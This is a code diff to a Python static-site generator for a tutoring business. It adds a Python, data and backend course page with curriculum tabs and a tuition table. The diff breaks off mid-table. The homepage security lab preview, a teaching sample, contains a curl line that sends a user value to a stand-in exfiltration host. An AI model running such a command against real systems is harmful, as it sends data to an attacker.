@@ -34,7 +34,7 @@ def _nav_current(slug: str, target: str) -> str:
 
 
 def _render_header(slug: str) -> str:
-    courses_active = slug in {"courses.html", "cybersecurity.html", "isc2-cc.html", "chess-and-strategy.html"}
+    courses_active = slug in {"courses.html", "cybersecurity.html", "python.html", "isc2-cc.html", "chess-and-strategy.html"}
     return f"""  <a href="#main-content" class="skip-link">Skip to main content</a>
 
   <header class="nav-shell">
@@ -60,6 +60,7 @@ def _render_header(slug: str) -> str:
           <ul id="courses-dropdown" class="nav-dropdown-menu" hidden>
             <li><a href="courses.html"{_nav_current(slug, "courses.html")}>All 1-to-1 Courses</a></li>
             <li><a href="cybersecurity.html"{_nav_current(slug, "cybersecurity.html")}>Cybersecurity &amp; Networking</a></li>
+            <li><a href="python.html"{_nav_current(slug, "python.html")}>Python, Data &amp; Backend (28+ Labs)</a></li>
             <li><a href="isc2-cc.html"{_nav_current(slug, "isc2-cc.html")}>ISC2 CC Exam Prep (23 Labs)</a></li>
             <li><a href="chess-and-strategy.html"{_nav_current(slug, "chess-and-strategy.html")}>Chess, Board Games &amp; Kids</a></li>
           </ul>
@@ -69,7 +70,7 @@ def _render_header(slug: str) -> str:
         <a href="software.html"{_nav_current(slug, "software.html")}>Software Studio</a>
         <a href="about.html"{_nav_current(slug, "about.html")}>About</a>
         <a href="contact.html"{_nav_current(slug, "contact.html")}>Contact</a>
-        <a class="pill pill-primary" href="contact.html?topic=cyber">Book 45-Min Trial</a>
+        <a class="pill pill-primary" href="contact.html">Book 45-Min Trial</a>
         <button type="button" id="theme-toggle" class="btn btn-ghost" aria-label="Toggle Dark Mode">🌙</button>
       </nav>
     </div>
@@ -85,6 +86,7 @@ FOOTER_HTML = """  <footer class="footer">
 
       <div class="footer-links" aria-label="Programs">
         <a href="cybersecurity.html">Cybersecurity Academy</a>
+        <a href="python.html">Python, Data &amp; Backend</a>
         <a href="isc2-cc.html">ISC2 CC Exam Prep</a>
         <a href="track-selector.html">Career Track Matcher</a>
         <a href="chess-and-strategy.html">Chess &amp; Strategy</a>
@@ -93,7 +95,8 @@ FOOTER_HTML = """  <footer class="footer">
       <div class="footer-links" aria-label="Studio &amp; Downloads">
         <a href="courses.html">All 1-to-1 Courses</a>
         <a href="software.html">Software Studio</a>
-        <a href="downloads/LogicBase_1to1_Programme_and_Pricing_Guide.pdf" target="_blank" rel="noopener">Programme PDF</a>
+        <a href="downloads/LogicBase_1to1_Programme_and_Pricing_Guide.pdf" target="_blank" rel="noopener">Cybersecurity PDF</a>
+        <a href="downloads/LogicBase_Python_1to1_Programme_Guide.pdf" target="_blank" rel="noopener">Python Programme PDF</a>
         <a href="contact.html">Book Trial / Contact</a>
       </div>
     </div>
@@ -180,9 +183,9 @@ def page_index() -> str:
             "url": f"{BASE_URL}/",
             "logo": f"{BASE_URL}/logicbase-logo.png",
             "email": "admin@baselogic.dev",
-            "description": "Worldwide 1-to-1 lab-first cybersecurity, networking, and strategy coaching alongside custom backend and EdTech software engineering.",
+            "description": "Worldwide 1-to-1 lab-first Cybersecurity, Python for Data Analysis & Automation, Backend Engineering, Networking, and Chess coaching alongside custom software engineering.",
             "areaServed": "Worldwide",
-            "founder": {"@type": "Person", "name": "Adewale", "jobTitle": "Software Engineer & Cybersecurity Educator"},
+            "founder": {"@type": "Person", "name": "Adewale", "jobTitle": "Software Engineer & Technical Educator"},
         },
         {
             "@context": "https://schema.org",
@@ -195,19 +198,20 @@ def page_index() -> str:
       <div class="container hero-grid">
         <div class="hero-copy reveal">
           <p class="eyebrow">Global 1-to-1 Lab-First Academy + Software Studio</p>
-          <h1>Master cybersecurity through live labs. Ship dependable software.</h1>
-          <p class="lede">Two core crafts built to one standard: <strong>strictly 1-to-1, hands-on technical coaching</strong> (zero group cohorts, zero dry slide marathons) and <strong>production-grade software engineering</strong>. Drive real investigations in Kali Linux, Wireshark, Packet Tracer &amp; Python over live screen share from anywhere in the world.</p>
+          <h1>Master cybersecurity &amp; Python through live labs. Ship dependable software.</h1>
+          <p class="lede">Two core crafts built to one standard: <strong>strictly 1-to-1, hands-on technical coaching</strong> (zero group cohorts, zero dry slide marathons) and <strong>production-grade software engineering</strong>. Drive real investigations and live code in Kali Linux, Wireshark, Packet Tracer, Python, Pandas &amp; SQL over screen share from anywhere in the world.</p>
 
           <div class="cta">
-            <a class="btn btn-primary" href="cybersecurity.html">Explore Cybersecurity Academy</a>
-            <a class="btn btn-orange" href="contact.html?topic=cyber">Book 45-Min Hands-On Trial</a>
+            <a class="btn btn-primary" href="courses.html">Explore 1-to-1 Courses</a>
+            <a class="btn btn-accent" href="python.html">Python &amp; Data Academy</a>
+            <a class="btn btn-orange" href="contact.html">Book 45-Min Trial</a>
           </div>
 
           <div class="hero-meta">
             <span>Zero Group Cohorts</span>
             <span class="badge-orange">100% Free Local Labs</span>
-            <span>7 Career Specialisations</span>
-            <span class="badge-orange">Chess &amp; Strategy Since 2015</span>
+            <span>Cybersecurity &amp; Python</span>
+            <span class="badge-orange">GitHub Portfolios From Day 1</span>
           </div>
         </div>
 
@@ -215,10 +219,11 @@ def page_index() -> str:
           <div class="lab-peek" id="lab-peek" aria-label="Interactive sample lab preview">
             <div class="lab-peek-head">
               <span class="lab-peek-title">Live Trial Preview &middot; Click a Clue</span>
-              <div class="lab-peek-tabs" role="tablist" aria-label="Sample security lab previews">
+              <div class="lab-peek-tabs" role="tablist" aria-label="Sample live lab previews">
                 <button type="button" class="lab-tab-btn" role="tab" id="lab-t1" aria-selected="true" aria-controls="lab-p1">1. Magic Bytes</button>
                 <button type="button" class="lab-tab-btn" role="tab" id="lab-t2" aria-selected="false" aria-controls="lab-p2">2. Base64 Script</button>
                 <button type="button" class="lab-tab-btn" role="tab" id="lab-t3" aria-selected="false" aria-controls="lab-p3">3. Auth Triage</button>
+                <button type="button" class="lab-tab-btn" role="tab" id="lab-t4" aria-selected="false" aria-controls="lab-p4">4. Python Audit</button>
               </div>
             </div>
 
@@ -226,7 +231,7 @@ def page_index() -> str:
               <pre>$ head -c 8 Q4_Invoice_Urgent.pdf | xxd
 00000000: 4d5a 9000 0300 0000   MZ......  &lt;-- Windows .exe!
 # Expected real PDF header: 2550 4446 (%PDF)</pre>
-              <p><strong>Day 0 skill:</strong> Learners spot disguised malware by inspecting raw hex headers rather than trusting filenames.</p>
+              <p><strong>Day 0 cyber skill:</strong> Learners spot disguised malware by inspecting raw hex headers rather than trusting filenames.</p>
             </div>
 
             <div class="lab-peek-panel" role="tabpanel" id="lab-p2" aria-labelledby="lab-t2" hidden>
@@ -238,12 +243,19 @@ curl https://pay-zuma-secure.example/exfil?user=admin</pre>
             <div class="lab-peek-panel" role="tabpanel" id="lab-p3" aria-labelledby="lab-t3" hidden>
               <pre>03:11:04 UTC  FAILED   t.okafor   185.220.101.47  (x6 bursts)
 03:14:09 UTC  SUCCESS  t.okafor   185.220.101.47  &lt;-- Compromised!</pre>
-              <p><strong>Hands-on investigation:</strong> Solve this exact 3-clue zero-install mini breach yourself during your 45-minute trial call.</p>
+              <p><strong>Cyber trial preview:</strong> Solve this exact 3-clue zero-install mini breach yourself during your 45-minute cybersecurity trial call.</p>
+            </div>
+
+            <div class="lab-peek-panel" role="tabpanel" id="lab-p4" aria-labelledby="lab-t4" hidden>
+              <pre>dups = df[df.duplicated("order_id")]       # ZM-104: ₦48,000 leaked!
+expired = df[df["sale_date"] &gt; "2025-01-15"]  # ZM-111: ₦14,000 promo
+# Total ZumaMart trial leaks caught live in Python: ₦84,500</pre>
+              <p><strong>Python trial preview:</strong> Run <em>Operation Revenue Leak</em> live in your browser (<a class="link" style="color:#ffd166;" href="contact.html?topic=python">book free 45-min Python trial &rarr;</a>).</p>
             </div>
 
             <div style="margin-top: 14px; display:flex; gap:10px; flex-wrap:wrap; align-items:center; justify-content:space-between;">
-              <a class="link" style="color:#7dd3fc;" href="track-selector.html">Match your career track (2 mins) &rarr;</a>
-              <a class="link" style="color:#ffd166;" href="contact.html?topic=cyber">Try it live with Adewale &rarr;</a>
+              <a class="link" style="color:#7dd3fc;" href="track-selector.html">Cyber Track Matcher (2 mins) &rarr;</a>
+              <a class="link" style="color:#ffd166;" href="python.html">Inspect 28-Session Python Track &rarr;</a>
             </div>
           </div>
         </div>
@@ -252,9 +264,9 @@ curl https://pay-zuma-secure.example/exfil?user=admin</pre>
 
     <section class="metrics-bar" aria-label="Academy highlights">
       <div class="container metrics-grid">
-        <div class="metric-item"><strong>114</strong><span>Custom Lab Sessions</span></div>
-        <div class="metric-item"><strong>7 Tracks</strong><span>Role Specialisations</span></div>
-        <div class="metric-item"><strong>23 Labs</strong><span>ISC2 CC Cherry-Picked</span></div>
+        <div class="metric-item"><strong>142+</strong><span>Custom Lab Sessions</span></div>
+        <div class="metric-item"><strong>28 Labs</strong><span>Python &amp; Data Flagship</span></div>
+        <div class="metric-item"><strong>7 Tracks</strong><span>Cyber Specialisations</span></div>
         <div class="metric-item"><strong>1-to-1</strong><span>Zero Group Cohorts</span></div>
         <div class="metric-item"><strong>Since 2015</strong><span>Private Mentorship</span></div>
       </div>
@@ -264,8 +276,8 @@ curl https://pay-zuma-secure.example/exfil?user=admin</pre>
       <div class="container">
         <div class="section-header reveal">
           <p class="eyebrow">Explore Logicbase</p>
-          <h2>Four specialised pillars under one roof.</h2>
-          <p class="lede">Every offering has its own dedicated roadmap, lab philosophy, and direct path to start.</p>
+          <h2>Six specialised pillars under one roof.</h2>
+          <p class="lede">Every offering has its own dedicated roadmap, live lab philosophy, and transparent path to start.</p>
         </div>
 
         <div class="track-grid">
@@ -279,6 +291,30 @@ curl https://pay-zuma-secure.example/exfil?user=admin</pre>
               <li>72–81 session career roadmaps + capstones</li>
             </ul>
             <p style="margin-top:16px;"><a class="link" href="cybersecurity.html">View full curriculum &amp; labs &rarr;</a></p>
+          </div>
+
+          <div class="track-card reveal">
+            <span class="status-badge available">Flagship &middot; 28 Labs</span>
+            <h3>Python for Data Analysis &amp; Automation</h3>
+            <p>Code-first 1-to-1 training from total beginner to automated business reporting, cleaning real messy CSVs, querying SQL databases, and visual storyboards.</p>
+            <ul class="feature-benefits">
+              <li>Python 3.12+, Pandas, NumPy, SQLite SQL &amp; Matplotlib</li>
+              <li>GitHub portfolio commits + PEP 257 docstrings from Session 1</li>
+              <li>28-session Flagship or 16-session Fast-Track + Capstone</li>
+            </ul>
+            <p style="margin-top:16px;"><a class="link" href="python.html">Explore 28-session Python track &rarr;</a></p>
+          </div>
+
+          <div class="track-card reveal">
+            <span class="status-badge available">Active &middot; Live Coding</span>
+            <h3>1-to-1 Backend Engineering &amp; APIs</h3>
+            <p>Practical live coaching for building real REST APIs, database models, authentication, and full-stack integrations—never stuck in tutorial loops.</p>
+            <ul class="feature-benefits">
+              <li>Django, FastAPI, or Node.js (NestJS) backends</li>
+              <li>SQL &amp; NoSQL: PostgreSQL, SQLite, MySQL &amp; MongoDB</li>
+              <li>Git branches, auth security &amp; traceback debugging</li>
+            </ul>
+            <p style="margin-top:16px;"><a class="link" href="python.html#backend">Explore 1-to-1 backend coaching &rarr;</a></p>
           </div>
 
           <div class="track-card reveal">
@@ -310,7 +346,7 @@ curl https://pay-zuma-secure.example/exfil?user=admin</pre>
             <h3>Software, APIs &amp; Cloud Builds</h3>
             <p>Custom web applications, backend APIs, secure cloud deployments, and offline/online assessment platforms engineered with clean architecture.</p>
             <ul class="feature-benefits">
-              <li>API-first architecture &amp; PostgreSQL data layers</li>
+              <li>API-first architecture &amp; SQL/NoSQL data layers</li>
               <li>Threat modelling &amp; secure CI/CD baked in</li>
               <li>Custom EdTech &amp; interactive lab tooling</li>
             </ul>
@@ -319,11 +355,11 @@ curl https://pay-zuma-secure.example/exfil?user=admin</pre>
         </div>
 
         <div class="education-cta reveal">
-          <h4>New Technical 1-to-1 Courses Coming Soon</h4>
-          <p>The exact same lab-first 1-to-1 methodology is expanding into dedicated courses for <strong>Software Engineering &amp; Backend</strong>, <strong>Python Programming</strong>, and <strong>JavaScript &amp; Modern Web</strong>.</p>
+          <h4>Python for Data Analysis &amp; Automation — Now Live!</h4>
+          <p>Our <strong>28-session 1-to-1 Python, Pandas &amp; SQL</strong> track and free 45-minute <em>Operation Revenue Leak</em> trial are ready today, alongside custom 1-to-1 Backend coaching—with <strong>Phase 2 Structured Backend SWE</strong> and <strong>JavaScript &amp; Modern Web</strong> next.</p>
           <div class="cta" style="justify-content:center;">
-            <a class="btn btn-primary" href="courses.html">Browse Full Course Catalogue</a>
-            <a class="btn btn-ghost" href="track-selector.html">Take 2-Min Cyber Track Matcher</a>
+            <a class="btn btn-primary" href="python.html">Explore Python Academy</a>
+            <a class="btn btn-ghost" href="courses.html">Browse Full Course Catalogue</a>
           </div>
         </div>
       </div>
@@ -344,29 +380,35 @@ curl https://pay-zuma-secure.example/exfil?user=admin</pre>
           </div>
           <div class="rhythm-step">
             <strong>2. Watch It Live</strong>
-            <span>A crisp demonstration inspecting real packet captures, logs, certificates, or virtual switches.</span>
+            <span>A crisp demonstration inspecting real packet captures, Python scripts, messy CSVs, or SQL queries.</span>
           </div>
           <div class="rhythm-step">
             <strong>3. Drive the Tools Live</strong>
-            <span>You share your screen and run every command yourself with calm 1-to-1 debugging and guidance.</span>
+            <span>You share your screen and write every command yourself with calm 1-to-1 debugging and guidance.</span>
           </div>
           <div class="rhythm-step">
             <strong>4. Practise Solo</strong>
-            <span>Download your offline PDF cheat sheet, lab files, and self-check quiz reviewed on your next call.</span>
+            <span>Leave with branded PDF sheets, local self-checkers, and GitHub practice tasks reviewed before your next call.</span>
           </div>
         </div>
 
         <div class="downloads-grid reveal" style="margin-top:32px;">
+          <a class="download-card" href="downloads/LogicBase_Python_1to1_Programme_Guide.pdf" target="_blank" rel="noopener">
+            <span class="dl-tag">Free PDF &middot; ₦12k/hr</span>
+            <strong>Python Programme &amp; Tuition Guide</strong>
+            <span class="small">Full Core, Data Analysis &amp; Backend roadmaps with exact per-track totals &amp; pack savings.</span>
+            <span class="link">Open PDF &rarr;</span>
+          </a>
           <a class="download-card" href="downloads/LogicBase_1to1_Programme_and_Pricing_Guide.pdf" target="_blank" rel="noopener">
             <span class="dl-tag">Free PDF &middot; 3 Pages</span>
-            <strong>Programme &amp; Pricing Guide</strong>
-            <span class="small">Full 5-tier pathway, flexible entry bundles, monthly pacing, and complete track matrix.</span>
+            <strong>Cybersecurity Pricing Guide</strong>
+            <span class="small">Full 5-tier cyber pathway, flexible entry bundles, monthly pacing &amp; track matrix.</span>
             <span class="link">Open PDF &rarr;</span>
           </a>
           <a class="download-card" href="downloads/00_Roadmaps_Overview.pdf" target="_blank" rel="noopener">
-            <span class="dl-tag">Free PDF &middot; Visual Map</span>
-            <strong>All 8 Career Tracks Overview</strong>
-            <span class="small">Compare session counts, live hours, capstones, and core prerequisites across tracks.</span>
+            <span class="dl-tag">Free PDF &middot; 8 Cyber Tracks</span>
+            <strong>Cybersecurity Career Tracks Overview</strong>
+            <span class="small">Compare session counts, live hours, capstones, and prerequisites across 7 branches.</span>
             <span class="link">Open PDF &rarr;</span>
           </a>
           <a class="download-card" href="downloads/09_ISC2_CC_Exam_Prep_Path.pdf" target="_blank" rel="noopener">
@@ -375,10 +417,10 @@ curl https://pay-zuma-secure.example/exfil?user=admin</pre>
             <span class="small">100% domain-aligned lab schedule + exam format facts and ISC2 Code of Ethics Canons.</span>
             <span class="link">Open PDF &rarr;</span>
           </a>
-          <a class="download-card download-highlight" href="contact.html?topic=cyber">
+          <a class="download-card download-highlight" href="contact.html">
             <span class="dl-tag">Live 45-Min Call</span>
             <strong>Book Your Hands-On Trial</strong>
-            <span class="small">Local (Nigeria) &amp; global (UK/US/CA/EU) timezones supported. Zero installs required.</span>
+            <span class="small">Choose Cybersecurity, Python Data Analysis, or Backend. Zero prior coding or paid tools needed.</span>
             <span class="link">Schedule Trial &rarr;</span>
           </a>
         </div>
@@ -386,8 +428,8 @@ curl https://pay-zuma-secure.example/exfil?user=admin</pre>
     </section>"""
     return _render_page(
         slug="index.html",
-        title="Logicbase | 1-to-1 Hands-On Cybersecurity Coaching & Software Studio",
-        description="Worldwide 1-to-1 lab-first Cybersecurity, Networking, ISC2 CC Prep & Chess coaching plus custom software engineering. Zero group cohorts; free local labs.",
+        title="Logicbase | 1-to-1 Hands-On Cybersecurity, Python Coaching & Software Studio",
+        description="Worldwide 1-to-1 lab-first Cybersecurity, Python for Data Analysis, Backend Engineering, ISC2 CC Prep & Chess coaching plus custom software engineering.",
         body_html=body,
         schemas=schemas,
     )
@@ -705,6 +747,285 @@ def page_isc2_cc() -> str:
 
 
 # ---------------------------------------------------------------------------
+# 3B. PYTHON, DATA ANALYSIS & BACKEND ENGINEERING (python.html)
+# ---------------------------------------------------------------------------
+def page_python() -> str:
+    schemas = [
+        {
+            "@context": "https://schema.org",
+            "@type": "Course",
+            "name": "Logicbase 1-to-1 Python, Data Analysis & Backend Coaching",
+            "description": "Code-first, strictly 1-to-1 Python programming, Pandas data analysis, SQLite SQL, workflow automation, and practical Backend API engineering with live screen-sharing.",
+            "provider": {"@type": "Organization", "name": "Logicbase Software & Educational Services", "url": f"{BASE_URL}/"},
+            "courseMode": "online",
+            "educationalLevel": "Beginner to Practitioner",
+        },
+        _breadcrumb("Python, Data & Backend", "python.html"),
+    ]
+    body = """    <section class="page-hero">
+      <div class="container">
+        <nav class="breadcrumb" aria-label="Breadcrumb">
+          <a href="index.html">Home</a> <span aria-hidden="true">/</span>
+          <a href="courses.html">1-to-1 Courses</a> <span aria-hidden="true">/</span>
+          <span>Python, Data &amp; Backend</span>
+        </nav>
+        <span class="status-badge available">Flagship Programme &middot; Strictly 1-to-1 &middot; Code-First &amp; Lab-First</span>
+        <h1>Python, Data Analysis &amp; Backend Engineering — Through Live Coding</h1>
+        <p class="lede">Stop trapping yourself in passive video tutorials. Watch live Python code written, broken, and debugged in real time—then share your screen to solve messy real-world datasets, document your functions cleanly (PEP 257), and push every project to GitHub from Session 1.</p>
+        <div class="cta">
+          <a class="btn btn-orange" href="contact.html?topic=python">Book Free 45-Min Python Trial</a>
+          <a class="btn btn-primary" href="downloads/LogicBase_Python_1to1_Programme_Guide.pdf" target="_blank" rel="noopener">Programme &amp; Tuition PDF</a>
+          <a class="btn btn-ghost" href="downloads/02_DATA_Python_for_Data_Analysis_and_Automation.pdf" target="_blank" rel="noopener">Data Track Roadmap PDF</a>
+        </div>
+      </div>
+    </section>
+
+    <section class="section">
+      <div class="container">
+        <div class="section-header reveal">
+          <p class="eyebrow">Full Curriculum Transparency</p>
+          <h2>28 Built Labs + Trial Workbench — Inspect Every Stage</h2>
+          <p class="lede">Start from absolute zero in Stage A Core (12 sessions), fast-track straight into Stage B Data Analysis &amp; Automation (16 sessions), or preview Phase 2 Backend SWE.</p>
+        </div>
+
+        <div class="tier-tabs" id="py-tier-tabs" role="tablist" aria-label="Python Curriculum Stages">
+          <button type="button" class="tier-tab-btn" role="tab" id="py-t1" aria-selected="true" aria-controls="py-p1">Stage A: Shared Python Core (M00–M03 · 12)</button>
+          <button type="button" class="tier-tab-btn" role="tab" id="py-t2" aria-selected="false" aria-controls="py-p2">Stage B (Flagship): Data &amp; Automation (M04–M08 · 16)</button>
+          <button type="button" class="tier-tab-btn" role="tab" id="py-t3" aria-selected="false" aria-controls="py-p3">Stage C (Phase 2): Secure Backend SWE (M09–M13 · 20)</button>
+          <button type="button" class="tier-tab-btn" role="tab" id="py-t4" aria-selected="false" aria-controls="py-p4">Free 45-Min Trial: Operation Revenue Leak</button>
+        </div>
+
+        <div class="tier-panel" role="tabpanel" id="py-p1" aria-labelledby="py-t1">
+          <div class="module-grid">
+            <div class="module-card"><span class="module-code">M00 &middot; 3 Sessions</span><h4>Workstation, GitHub Day-1 &amp; Strings</h4><p>Install Python 3.12+ &amp; VS Code, launch your <code>my-python-journey</code> repo (<code>S01</code>), build a <em>SwiftHaul</em> VAT calculator (<code>S02</code>), and clean 15 garbled <em>ZumaMart</em> strings (<code>S03</code>).</p></div>
+            <div class="module-card"><span class="module-code">M01 &middot; 3 Sessions</span><h4>Logic, Loops &amp; Debugging Mindset</h4><p>Booleans &amp; <em>MetroMed</em> patient triage rules (<code>S01</code>), <em>KudaPay</em> batch fraud accumulator loops (<code>S02</code>), VS Code breakpoints &amp; defensive <code>try/except</code> fuel rescue (<code>S03</code>).</p></div>
+            <div class="module-card"><span class="module-code">M02 &middot; 3 Sessions</span><h4>Data Structures, Functions &amp; Docstrings</h4><p>Lists/tuples &amp; <em>SwiftHaul</em> SLA metrics (<code>S01</code>), nested dicts/sets clinic lookup (<code>S02</code>), modular typed functions with <strong>PEP 257 docstrings</strong> enforced offline (<code>S03</code>).</p></div>
+            <div class="module-card"><span class="module-code">M03 &middot; 3 Sessions</span><h4>Files, <code>venv</code>, PRs &amp; Core CLI Milestone</h4><p><code>pathlib</code> JSON-to-CSV deduplicator (<code>S01</code>), virtual environments &amp; Git feature branches/PRs (<code>S02</code>), and the <strong>150-Row <em>SwiftHaul</em> Expense Cleaner CLI</strong> milestone (<code>S03</code>).</p></div>
+          </div>
+        </div>
+
+        <div class="tier-panel" role="tabpanel" id="py-p2" aria-labelledby="py-t2" hidden>
+          <div class="module-grid">
+            <div class="module-card"><span class="module-code">M04 &middot; 3 Sessions</span><h4>JupyterLab, NumPy &amp; Pandas Foundations</h4><p>Vectorised 500-trip <em>SwiftHaul</em> SLA notebook (<code>S01</code>), <em>MetroMed</em> 1,200-row CSV ingestion audit (<code>S02</code>), and 6 <em>KudaPay</em> <code>.loc</code>/<code>np.where</code> risk filters (<code>S03</code>).</p></div>
+            <div class="module-card"><span class="module-code">M05 &middot; 3 Sessions</span><h4>Real-World Data Cleaning &amp; Merges</h4><p>Fix broken <code>₦</code>/<code>TBD</code> amounts &amp; deduplicate timestamps (<code>1,600 &rarr; 1,446</code>, <code>S01</code>), mixed date parsing (<code>S02</code>), and prevent <code>groupby</code>/<code>merge</code> row explosions (<code>S03</code>).</p></div>
+            <div class="module-card"><span class="module-code">M06 &middot; 3 Sessions</span><h4>Analytical SQL with SQLite &amp; Python</h4><p>Query 5-table <code>kudapay_operations.db</code> (<code>S01</code>), catch 6 zero-settled merchants via <code>LEFT JOIN</code> (<code>S02</code>), and run CTEs, <code>DENSE_RANK()</code> &amp; <code>pd.read_sql_query</code> (<code>S03</code>).</p></div>
+            <div class="module-card"><span class="module-code">M07 &middot; 4 Sessions</span><h4>Storyboards, Excel &amp; REST APIs</h4><p>Exploratory Matplotlib/Seaborn charts (<code>S01</code>), 300-DPI executive storyboard (<code>S02</code>), automated multi-tab <code>openpyxl</code> Excel workbooks with formulas (<code>S03</code>), and local REST API HTML briefings (<code>S04</code>).</p></div>
+            <div class="module-card"><span class="module-code">M08 &middot; 3 Sessions</span><h4>Portfolio Capstone &amp; Career Launch</h4><p>Reconcile <strong>4 sources</strong> (CSV, Excel, SQLite, JSON), verify Pandas vs SQLite parity (<code>₦4.66M</code> expired promo audit), present an 8-min walkthrough, and pass timed interview drills.</p></div>
+          </div>
+        </div>
+
+        <div class="tier-panel" role="tabpanel" id="py-p3" aria-labelledby="py-t3" hidden>
+          <div class="module-grid">
+            <div class="module-card"><span class="module-code">M09 &middot; 4 Sessions</span><h4>OOP, Clean Architecture &amp; <code>pytest</code></h4><p>Classes, dataclasses, composition boundaries, <code>pytest</code> fixtures &amp; mocking, <code>pyproject.toml</code>, <code>ruff</code> formatting &amp; static typing.</p></div>
+            <div class="module-card"><span class="module-code">M10 &middot; 4 Sessions</span><h4>Relational DBs &amp; SQLAlchemy 2.0 ORM</h4><p>Schema normalisation, indexing, PostgreSQL &amp; SQLite data layers, Alembic migrations, safe transactions &amp; eliminating N+1 queries.</p></div>
+            <div class="module-card"><span class="module-code">M11 &middot; 4 Sessions</span><h4>Modern REST APIs with FastAPI</h4><p>HTTP/REST design, OpenAPI docs, strict Pydantic request/response schemas, layered dependency injection, pagination &amp; API tests.</p></div>
+            <div class="module-card"><span class="module-code">M12 &middot; 4 Sessions</span><h4>Auth, RBAC &amp; OWASP API Security</h4><p>Argon2 password hashing, stateless JWT access/refresh tokens, role-based access control, preventing IDOR/BOLA flaws &amp; rate limiting.</p></div>
+            <div class="module-card"><span class="module-code">M13 &middot; 4 Sessions</span><h4>Docker, Observability &amp; API Capstone</h4><p>Multi-stage Dockerfiles, Compose stacks (App + DB), <code>.env</code> secrets hygiene, health checks, and deploying the <em>KudaPay Ledger</em> backend capstone.</p></div>
+          </div>
+        </div>
+
+        <div class="tier-panel" role="tabpanel" id="py-p4" aria-labelledby="py-t4" hidden>
+          <div class="module-grid">
+            <div class="module-card"><span class="module-code">Zero Installs Required &middot; Clue 1</span><h4>ZM-104 Duplicate Order (₦48,000)</h4><p>Toggle live Python filters inside your browser workbench to spot double-counted checkout records cleanly with <code>seen = set()</code> and <code>drop_duplicates(subset=['order_id'])</code>.</p></div>
+            <div class="module-card"><span class="module-code">Live Validation &middot; Clue 2</span><h4>ZM-107 Negative Price Glitch (-₦22,500)</h4><p>See why silent negative values corrupt revenue totals—and catch defective rows instantaneously with explicit defensive guards.</p></div>
+            <div class="module-card"><span class="module-code">Business Logic &middot; Clue 3</span><h4>ZM-111 Expired Promo Leak (₦14,000)</h4><p>Expose an expired <code>XMAS2024</code> coupon quietly draining ₦14,000 on 2025 sales—bringing total audited leakage caught in 15 minutes to <strong>₦84,500</strong>, followed by your 8-Q Track Match.</p></div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <section id="backend" class="section alt">
+      <div class="container">
+        <div class="section-header reveal">
+          <p class="eyebrow">Project-Driven Live Coaching &middot; Available Now</p>
+          <h2>1-to-1 Backend Engineering &amp; API Coaching</h2>
+          <p class="lede">Already aiming directly at backend web development, uni software projects, or portfolio APIs? Book 1-to-1 live coaching tailored to your target stack today.</p>
+        </div>
+
+        <div class="pillars reveal">
+          <div class="pillar">
+            <h3>Production REST APIs</h3>
+            <p>Build real endpoints, layered services, validation, and frontend-to-backend integrations in <strong>Python (Django or FastAPI)</strong> or <strong>Node.js (NestJS)</strong>—focusing deeply on one stack so you never feel overwhelmed.</p>
+          </div>
+          <div class="pillar">
+            <h3>Pragmatic SQL &amp; NoSQL Databases</h3>
+            <p>Learn how to choose and model the right database for the problem across <strong>PostgreSQL, SQLite, MySQL, and MongoDB</strong>—writing clean schemas, joins, migrations, and safe queries.</p>
+          </div>
+          <div class="pillar">
+            <h3>Auth, Security &amp; GitHub Workflow</h3>
+            <p>Implement login/signup, password hashing, JWT/sessions, role-based access control, Git branches/PRs, and real traceback debugging on live screen share.</p>
+          </div>
+        </div>
+
+        <div class="education-cta reveal" style="margin-top:32px;">
+          <h4>Need Backend Mentoring Now — Or the Structured Phase 2 Path?</h4>
+          <p>Start immediately with <strong>Stage A Shared Core (M00–M03)</strong> or book bespoke <strong>1-to-1 Backend API &amp; Database</strong> sessions tailored to your active app or career transition.</p>
+          <div class="cta" style="justify-content:center;">
+            <a class="btn btn-orange" href="contact.html?topic=backend">Book Free 45-Min Backend Trial &rarr;</a>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <section class="section">
+      <div class="container">
+        <div class="section-header reveal">
+          <p class="eyebrow eyebrow-orange" id="py-tuition-heading">Transparent Pricing &amp; Zero Lock-In</p>
+          <h2>Know Your Exact Tuition Liability Upfront</h2>
+          <p class="lede">Billed cleanly at <strong>₦12,000/hr base rate</strong> (<strong>₦18,000</strong> per structured 90-min session) with <strong>5h (₦55,000)</strong> and <strong>10h (₦105,000)</strong> prepaid pack savings up to <strong>12.5%</strong>. International learners may request USD / GBP rates directly.</p>
+        </div>
+
+        <div tabindex="0" role="region" aria-labelledby="py-tuition-heading" class="table-wrap reveal">
+          <table class="data-table">
+            <caption class="sr-only">Exact total tuition liability by selected Python and Backend coaching track</caption>
+            <thead>
+              <tr>
+                <th scope="col">Selected Track</th>
+                <th scope="col">Sessions &amp; Hours</th>
+                <th scope="col">Standard Total (₦12k/hr)</th>
+                <th scope="col">Best Prepaid Pack Total</th>
+                <th scope="col">Monthly Pace (2&times;90m/wk)</th>
+              </tr>
+            </thead>
+            <tbody>
+              <tr>
+                <th scope="row">Track 1: Shared Python Core (M00–M03)</th>
+                <td>12 sessions &middot; 18 hrs (~6 wks)</td>
+                <td><strong>₦216,000</strong></td>
+                <td><strong>₦196,000</strong> (1&times;10h + 1&times;5h + 3&times;1h &middot; Save ₦20k)</td>
+                <td>₦144,000/mo (~₦126k w/ packs)</td>
+              </tr>
+              <tr>
+                <th scope="row">Track 2 (Flagship): Data Analysis &amp; Automation (M00–M08)</th>
+                <td>28 sessions &middot; 42 hrs (~3.5 mos)</td>
+                <td><strong>₦504,000</strong></td>
+                <td><strong>₦444,000</strong> (4&times;10h + 2&times;1h &middot; Save ₦60k)</td>
+                <td>₦144,000/mo (~₦126k w/ packs)</td>
+              </tr>
+              <tr>
+                <th scope="row">Track 2B: Fast-Track Data Branch Only (M04–M08)</th>
+                <td>16 sessions &middot; 24 hrs (~2 mos)</td>
+                <td><strong>₦288,000</strong></td>
+                <td><strong>₦258,000</strong> (2&times;10h + 4&times;1h &middot; Save ₦30k)</td>
+                <td>₦144,000/mo (~₦126k w/ packs)</td>
+              </tr>
+              <tr>
+                <th scope="row">Track 3 (Preview): Secure Backend SWE (M00–M03 + M09–M13)</th>
+                <td>32 sessions &middot; 48 hrs (~4 mos)</td>
+                <td><strong>₦576,000</strong></td>
+                <td><strong>₦511,000</strong> (4&times;10h + 1&times;5h + 3&times;1h &middot; Save ₦65k)</td>
+                <td>₦144,000/mo (~₦126k w/ packs)</td>
+              </tr>
+              <tr>
+                <th scope="row">Track 4: Complete Data + Backend Practitioner (M00–M13)</th>
